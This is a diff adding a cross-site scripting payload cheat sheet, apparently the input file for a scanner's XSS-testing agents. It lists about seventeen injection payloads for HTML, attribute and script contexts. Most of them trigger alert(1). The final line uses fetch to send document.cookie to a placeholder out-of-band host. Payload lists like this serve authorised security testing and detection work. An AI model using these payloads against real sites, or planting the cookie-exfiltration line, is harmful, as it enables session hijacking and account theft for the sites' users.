@@ -1,0 +1,22 @@
+# XSS payload cheat sheet
+# One payload per line. Lines starting with # are ignored. Blank lines ignored.
+# Edit freely — payload_agent.py, xss_agent.py reload this file on every scan
+# (no restart needed).
+
+<script>alert(1)</script>
+"><svg onload=alert(1)>
+javascript:alert(1)
+'><img src=x onerror=alert(1)>
+<img src=x onerror=alert(document.domain)>
+<svg/onload=alert(1)>
+"><script>alert(String.fromCharCode(88,83,83))</script>
+'-alert(1)-'
+</script><script>alert(1)</script>
+<iframe src="javascript:alert(1)"></iframe>
+<body onload=alert(1)>
+<input autofocus onfocus=alert(1)>
+<details open ontoggle=alert(1)>
+"onmouseover="alert(1)
+';alert(1)//
+<svg><script>alert&#40;1&#41;</script></svg>
+<img src="x" onerror="fetch('https://YOUR-OAST-DOMAIN/'+document.cookie)">
